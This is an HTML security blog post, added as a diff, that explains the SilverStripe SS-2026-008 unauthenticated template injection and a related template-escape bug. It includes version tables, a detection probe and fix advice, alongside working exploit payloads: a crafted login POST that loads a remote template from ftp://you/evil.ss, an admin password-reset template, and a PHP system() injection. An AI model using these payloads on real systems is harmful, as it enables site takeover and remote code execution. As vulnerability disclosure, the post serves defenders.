@@ -1,0 +1,340 @@
+<!DOCTYPE html>
+<html lang="en" dir="auto" data-theme="auto">
+
+<head><script src="/livereload.js?mindelay=10&amp;v=2&amp;port=1313&amp;path=livereload" data-no-instant defer></script><meta charset="utf-8">
+<meta http-equiv="X-UA-Compatible" content="IE=edge">
+<meta name="viewport" content="width=device-width, initial-scale=1, shrink-to-fit=no">
+<meta name="robots" content="noindex, nofollow">
+<title>SilverStripe SS-2026-008 and the &lt;%t %&gt; Template Escape | Beckhamsterz Blog</title>
+<meta name="keywords" content="">
+<meta name="description" content="One unauthenticated POST to admin takeover, and RCE on older versions.
+SilverStripe shipped SS-2026-008 in November 2026 (CVSS 9.1, &ldquo;unauthenticated RCE via form
+submissions&rdquo;). It&rsquo;s really two bugs with two patches, and you only get full RCE when both are
+unpatched.
+Bug #1: SS-2026-008, unauthenticated SSTI
+It&rsquo;s two flaws chained. First, form submissions run an action_&lt;name&gt; POST field as a method of
+that name, and the vulnerable code never checked that method was an allowed form action, so any
+public method on the Form was callable with no auth. Sending action_setTemplate makes the handler
+call $form-&gt;setTemplate($yourVars), pinning your whole parameter array as the form&rsquo;s template (just
+a per-render property, nothing persisted). Second, when the form renders, the loader walks that
+array, treats any value ending in .ss as a path, and its file-exists check accepted URL schemes. So
+you slip one arbitrary parameter holding ftp://you/evil.ss into the same POST and the loader
+fetches and compiles your remote template. SilverStripe fixed both at once: an allowed-action check
+on the dispatch, and a scheme check in the loader. Now you control a rendered template.">
+<meta name="author" content="Beckham">
+<link rel="canonical" href="http://localhost:1313/post/ss-2026-008/">
+<link crossorigin="anonymous" href="/assets/css/stylesheet.5d05b7239148dd8dbce5b35ef77b535d2aa26c184dfa872d0585b489025eb37a.css" integrity="sha256-XQW3I5FI3Y285bNe93tTXSqibBhN&#43;octBYW0iQJes3o=" rel="preload stylesheet" as="style">
+<link rel="icon" href="http://localhost:1313/favicon.ico">
+<link rel="icon" type="image/png" sizes="16x16" href="http://localhost:1313/favicon-16x16.png">
+<link rel="icon" type="image/png" sizes="32x32" href="http://localhost:1313/favicon-32x32.png">
+<link rel="apple-touch-icon" href="http://localhost:1313/apple-touch-icon.png">
+<link rel="mask-icon" href="http://localhost:1313/safari-pinned-tab.svg">
+<meta name="theme-color" content="#2e2e33">
+<meta name="msapplication-TileColor" content="#2e2e33">
+<link rel="alternate" hreflang="en" href="http://localhost:1313/post/ss-2026-008/">
+<noscript>
+    <style>
+        #theme-toggle,
+        .top-link {
+            display: none;
+        }
+
+    </style>
+    <style>
+        @media (prefers-color-scheme: dark) {
+            :root {
+                --theme: rgb(29, 30, 32);
+                --entry: rgb(46, 46, 51);
+                --primary: rgb(218, 218, 219);
+                --secondary: rgb(155, 156, 157);
+                --tertiary: rgb(65, 66, 68);
+                --content: rgb(196, 196, 197);
+                --code-block-bg: rgb(46, 46, 51);
+                --code-bg: rgb(55, 56, 62);
+                --border: rgb(51, 51, 51);
+                color-scheme: dark;
+            }
+
+            .list {
+                background: var(--theme);
+            }
+
+            .toc {
+                background: var(--entry);
+            }
+        }
+
+        @media (prefers-color-scheme: light) {
+            .list::-webkit-scrollbar-thumb {
+                border-color: var(--code-bg);
+            }
+        }
+
+    </style>
+</noscript>
+<script>
+    if (localStorage.getItem("pref-theme") === "dark") {
+        document.querySelector("html").dataset.theme = 'dark';
+    } else if (localStorage.getItem("pref-theme") === "light") {
+       document.querySelector("html").dataset.theme = 'light';
+    } else if (window.matchMedia('(prefers-color-scheme: dark)').matches) {
+        document.querySelector("html").dataset.theme = 'dark';
+    } else {
+        document.querySelector("html").dataset.theme = 'light';
+    }
+
+</script>
+</head>
+<body id="top">
+    <header class="header">
+    <nav class="nav">
+        <div class="logo">
+            <a href="http://localhost:1313/" accesskey="h" title="Beckhamsterz Blog (Alt + H)">Beckhamsterz Blog</a>
+            <div class="logo-switches">
+                <button id="theme-toggle" accesskey="t" title="(Alt + T)" aria-label="Toggle theme">
+                    <svg id="moon" xmlns="http://www.w3.org/2000/svg" width="24" height="18" viewBox="0 0 24 24"
+                        fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round"
+                        stroke-linejoin="round">
+                        <path d="M21 12.79A9 9 0 1 1 11.21 3 7 7 0 0 0 21 12.79z"></path>
+                    </svg>
+                    <svg id="sun" xmlns="http://www.w3.org/2000/svg" width="24" height="18" viewBox="0 0 24 24"
+                        fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round"
+                        stroke-linejoin="round">
+                        <circle cx="12" cy="12" r="5"></circle>
+                        <line x1="12" y1="1" x2="12" y2="3"></line>
+                        <line x1="12" y1="21" x2="12" y2="23"></line>
+                        <line x1="4.22" y1="4.22" x2="5.64" y2="5.64"></line>
+                        <line x1="18.36" y1="18.36" x2="19.78" y2="19.78"></line>
+                        <line x1="1" y1="12" x2="3" y2="12"></line>
+                        <line x1="21" y1="12" x2="23" y2="12"></line>
+                        <line x1="4.22" y1="19.78" x2="5.64" y2="18.36"></line>
+                        <line x1="18.36" y1="5.64" x2="19.78" y2="4.22"></line>
+                    </svg>
+                </button>
+            </div>
+        </div>
+        <ul id="menu">
+        </ul>
+    </nav>
+</header>
+<main class="main">
+
+<article class="post-single">
+  <header class="post-header">
+    
+    <h1 class="post-title entry-hint-parent">
+      SilverStripe SS-2026-008 and the &lt;%t %&gt; Template Escape
+    </h1>
+    <div class="post-meta"><span title='2026-12-12 00:00:00 +1300 NZDT'>December 12, 2026</span>&nbsp;·&nbsp;<span>Beckham</span>
+
+</div>
+  </header> <div class="toc">
+    <details >
+        <summary accesskey="c" title="(Alt + C)">
+            <span class="details">Table of Contents</span>
+        </summary>
+
+        <div class="inner"><ul>
+                <li>
+                    <a href="#bug-1-ss-2026-008-unauthenticated-ssti" aria-label="Bug #1: SS-2026-008, unauthenticated SSTI">Bug #1: SS-2026-008, unauthenticated SSTI</a></li>
+                <li>
+                    <a href="#bug-2-the-t--escape-cve-2026-54718--54721" aria-label="Bug #2: the &lt;%t %&gt; escape (CVE-2026-54718 / 54721)">Bug #2: the &lt;%t %&gt; escape (CVE-2026-54718 / 54721)</a></li>
+                <li>
+                    <a href="#vulnerable-versions" aria-label="Vulnerable versions">Vulnerable versions</a></li>
+                <li>
+                    <a href="#checking-a-target" aria-label="Checking a target">Checking a target</a></li>
+                <li>
+                    <a href="#fixing-it" aria-label="Fixing it">Fixing it</a>
+                </li>
+            </ul>
+        </div>
+    </details>
+</div>
+
+  <div class="post-content"><p><em>One unauthenticated POST to admin takeover, and RCE on older versions.</em></p>
+<p>SilverStripe shipped SS-2026-008 in November 2026 (CVSS 9.1, &ldquo;unauthenticated RCE via form
+submissions&rdquo;). It&rsquo;s really two bugs with two patches, and you only get full RCE when both are
+unpatched.</p>
+<h2 id="bug-1-ss-2026-008-unauthenticated-ssti">Bug #1: SS-2026-008, unauthenticated SSTI<a hidden class="anchor" aria-hidden="true" href="#bug-1-ss-2026-008-unauthenticated-ssti">#</a></h2>
+<p>It&rsquo;s two flaws chained. First, form submissions run an <code>action_&lt;name&gt;</code> POST field as a method of
+that name, and the vulnerable code never checked that method was an allowed form action, so any
+public method on the Form was callable with no auth. Sending <code>action_setTemplate</code> makes the handler
+call <code>$form-&gt;setTemplate($yourVars)</code>, pinning your whole parameter array as the form&rsquo;s template (just
+a per-render property, nothing persisted). Second, when the form renders, the loader walks that
+array, treats any value ending in <code>.ss</code> as a path, and its file-exists check accepted URL schemes. So
+you slip one arbitrary parameter holding <code>ftp://you/evil.ss</code> into the same POST and the loader
+fetches and compiles your remote template. SilverStripe fixed both at once: an allowed-action check
+on the dispatch, and a scheme check in the loader. Now you control a rendered template.</p>
+<p>That by itself isn&rsquo;t code execution. Your template can call real methods like <code>$changePassword</code> or
+<code>$List</code>, but only methods already in scope. Enough to reset the admin password and read any DB table,
+not to call <code>system()</code>. For a real shell you&rsquo;d need a gadget: an existing method you can reach from
+the template that writes a file or runs a command. Without one it&rsquo;s a unauthenticated SSTI, not RCE.
+The vendor still calls it &ldquo;RCE&rdquo; maybe because it feeds Bug #2.</p>
+<pre tabindex="0"><code>POST /Security/login/default/LoginForm/httpSubmission/forTemplate HTTP/1.1
+Host: target
+
+SecurityID=&lt;someval&gt;&amp;action_setTemplate=1&amp;T=ftp://you/evil.ss
+</code></pre><p>evil.ss</p>
+<pre tabindex="0"><code>&lt;% loop $List(&#39;SilverStripe\Security\Member&#39;).filter(&#39;Email&#39;,&#39;admin@site&#39;) %&gt;$changePassword(&#39;new&#39;)&lt;% end_loop %&gt;
+</code></pre><p>Reset the hash, log in. Works on any version of the template engine.</p>
+<h2 id="bug-2-the-t--escape-cve-2026-54718--54721">Bug #2: the <code>&lt;%t %&gt;</code> escape (CVE-2026-54718 / 54721)<a hidden class="anchor" aria-hidden="true" href="#bug-2-the-t--escape-cve-2026-54718--54721">#</a></h2>
+<p>One quoting mistake. PHP single quotes print text as-is; double quotes run anything hidden inside.
+The compiler that converts .ss into PHP wraps the <code>&lt;%t %&gt;</code> text in double quotes, so <code>{${system('id')}}</code> runs instead of
+printing.</p>
+<pre tabindex="0"><code>&lt;%t X &#34;{${&#39;system&#39;(&#39;id&#39;)}}&#34; %&gt;      -&gt;      uid=33(www-data)....
+</code></pre><p>It pasted your text straight into the generated PHP, double-quoted:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-php" data-lang="php"><span style="display:flex;"><span>$res[<span style="color:#e6db74">&#39;php&#39;</span>] <span style="color:#f92672">.=</span> <span style="color:#e6db74">&#34;,</span><span style="color:#e6db74">$sub[text]</span><span style="color:#e6db74">&#34;</span>;
+</span></span></code></pre></div><p>Arbitrary PHP at compile time. The fix emits it single-quoted, so the text stays inert. RCE needs
+two things: a sink that renders a <code>&lt;%t %&gt;</code> you control, and a still-vulnerable parser. Patched
+parser, you stop at admin takeover.</p>
+<h2 id="vulnerable-versions">Vulnerable versions<a hidden class="anchor" aria-hidden="true" href="#vulnerable-versions">#</a></h2>
+<p>SS-2026-008 (the SSTI): anything below the 24 Nov 2026 releases. Framework 4.13.45, 5.0.24, 5.1.24,
+5.2.23, 5.3.24, 5.4.31, 6.0.17, 6.1.17, 6.2.15, 6.3.10, and template-engine 1.0.3.</p>
+<p>The <code>&lt;%t %&gt;</code> escape is a different list, pulled from the parser source:</p>
+<table>
+	<thead>
+			<tr>
+					<th>Package / branch</th>
+					<th>Vulnerable</th>
+					<th>Fixed</th>
+			</tr>
+	</thead>
+	<tbody>
+			<tr>
+					<td><code>template-engine</code> (CMS 6)</td>
+					<td>1.0.0 only</td>
+					<td>1.0.1</td>
+			</tr>
+			<tr>
+					<td><code>framework</code> 5.4</td>
+					<td>≤ 5.4.29</td>
+					<td>5.4.30</td>
+			</tr>
+			<tr>
+					<td><code>framework</code> 4.13 / 5.0 / 5.1 / 5.2 / 5.3</td>
+					<td>every release, incl. the Nov tags</td>
+					<td>never fixed</td>
+			</tr>
+	</tbody>
+</table>
+<p>The last row matters. The <code>&lt;%t %&gt;</code> fix only landed on 5.4 and the CMS 6 template-engine package,
+never on 4.13 or 5.0–5.3. A site on 5.3.24 or 4.13.45, fully patched for SS-2026-008, still carries
+the arbitrary-PHP bug, so anything that renders user input as a template there is a straight shot to
+RCE. That escape also surfaced in two authenticated module fields: UserForms (CVE-2026-54721) and
+AdvancedWorkflow (CVE-2026-54718).</p>
+<h2 id="checking-a-target">Checking a target<a hidden class="anchor" aria-hidden="true" href="#checking-a-target">#</a></h2>
+<p>If you&rsquo;re on the server, pull the versions and compare to the tables:</p>
+<pre tabindex="0"><code>composer show silverstripe/framework silverstripe/template-engine
+</code></pre><p>Black-box, probe the login form. Take a normal login POST to <code>/Security/login/default/LoginForm</code>
+(with its CSRF token) and rename the action field from <code>action_doLogin</code> to <code>action_setTemplate</code>. A
+patched target refuses it:</p>
+<pre tabindex="0"><code>Action &#34;setTemplate&#34; not allowed on form (Class: &#34;SilverStripe\Security\MemberAuthenticator\MemberLoginForm&#34;)
+</code></pre><p>No such error means the action dispatched and the auth half is open.</p>
+<p>For the <code>&lt;%t %&gt;</code> escape, version is the whole answer: patched means template-engine ≥ 1.0.1 (CMS 6)
+or framework ≥ 5.4.30 (CMS 5.4), and every 4.13 / 5.0–5.3 is vulnerable regardless. Check the engine,
+not the module version.</p>
+<p>Full PoC &amp; labs within this repo: <a href="https://github.com/beckhamsterz/SS-2026-008-PoC">SS-2026-008-PoC</a>.</p>
+<h2 id="fixing-it">Fixing it<a hidden class="anchor" aria-hidden="true" href="#fixing-it">#</a></h2>
+<p>Framework to the versions above and template-engine ≥ 1.0.3. For the <code>&lt;%t %&gt;</code> escape, template-engine
+≥ 1.0.1 or framework ≥ 5.4.30. CMS 4 and 5.0–5.3 have no fixed release, so upgrade to 5.4.30+/6.x or
+patch the parser. Stuck: lock <code>/Security</code> and <code>/admin</code> to trusted IPs and disable <code>allow_url_fopen</code>.</p>
+<p>Links:</p>
+<ul>
+<li><a href="https://github.com/beckhamsterz/SS-2026-008-PoC">GitHub PoC</a></li>
+<li><a href="https://www.silverstripe.org/download/security-releases/ss-2026-008">SS-2026-008</a></li>
+<li><a href="https://www.silverstripe.org/blog/critical-silverstripe-cms-security-patches-november-2026">November patches for SS-2026-008 for unauth ssti</a></li>
+<li><a href="https://www.silverstripe.org/blog/silverstripe-cms-security-patches-june-2026">June patches for template escape</a></li>
+<li><a href="https://www.silverstripe.org/download/security-releases/cve-2026-54721">CVE-2026-54721</a></li>
+<li><a href="https://www.silverstripe.org/download/security-releases/cve-2026-54718">CVE-2026-54718</a></li>
+<li><a href="https://github.com/silverstripe/silverstripe-framework/pull/12077/changes/31af9f37906c96bc295dab651482c9f119f8be46">SS-2026-008 v6 framework patch</a></li>
+<li><a href="https://github.com/silverstripe/silverstripe-template-engine/pull/30/changes/b1fcfe3f7c97da0001d8cb624d15d33f19e829df">SS-2026-008 v6 template engine patch</a></li>
+</ul>
+
+
+  </div>
+
+  <footer class="post-footer">
+    <ul class="post-tags">
+    </ul>
+  </footer>
+</article>
+    </main>
+    
+<footer class="footer">
+        <span>&copy; 2026 <a href="http://localhost:1313/">Beckhamsterz Blog</a></span> · 
+
+    <span>
+        Powered by
+        <a href="https://gohugo.io/" rel="noopener noreferrer" target="_blank">Hugo</a> &
+        <a href="https://github.com/adityatelange/hugo-PaperMod/" rel="noopener" target="_blank">PaperMod</a>
+    </span>
+</footer>
+<a href="#top" aria-label="go to top" title="Go to Top (Alt + G)" class="top-link" id="top-link" accesskey="g">
+    <svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 12 6" fill="currentColor">
+        <path d="M12 6H0l6-6z" />
+    </svg>
+</a>
+
+<script>
+    let menu = document.getElementById('menu');
+    if (menu) {
+        
+        const scrollPosition = localStorage.getItem("menu-scroll-position");
+        if (scrollPosition) {
+            menu.scrollLeft = parseInt(scrollPosition, 10);
+        }
+        
+        menu.onscroll = function () {
+            localStorage.setItem("menu-scroll-position", menu.scrollLeft);
+        }
+    }
+
+    document.querySelectorAll('a[href^="#"]').forEach(anchor => {
+        anchor.addEventListener("click", function (e) {
+            e.preventDefault();
+            var id = this.getAttribute("href").substr(1);
+            if (!window.matchMedia('(prefers-reduced-motion: reduce)').matches) {
+                document.querySelector(`[id='${decodeURIComponent(id)}']`).scrollIntoView({
+                    behavior: "smooth"
+                });
+            } else {
+                document.querySelector(`[id='${decodeURIComponent(id)}']`).scrollIntoView();
+            }
+            if (id === "top") {
+                history.replaceState(null, null, " ");
+            } else {
+                history.pushState(null, null, `#${id}`);
+            }
+        });
+    });
+
+</script>
+<script>
+    var mybutton = document.getElementById("top-link");
+    window.onscroll = function () {
+        if (document.body.scrollTop > 800 || document.documentElement.scrollTop > 800) {
+            mybutton.style.visibility = "visible";
+            mybutton.style.opacity = "1";
+        } else {
+            mybutton.style.visibility = "hidden";
+            mybutton.style.opacity = "0";
+        }
+    };
+
+</script>
+<script>
+    document.getElementById("theme-toggle").addEventListener("click", () => {
+        const html = document.querySelector("html");
+        if (html.dataset.theme === "dark") {
+            html.dataset.theme = 'light';
+            localStorage.setItem("pref-theme", 'light');
+        } else {
+            html.dataset.theme = 'dark';
+            localStorage.setItem("pref-theme", 'dark');
+        }
+    })
+
+</script>
+</body>
+
+</html>
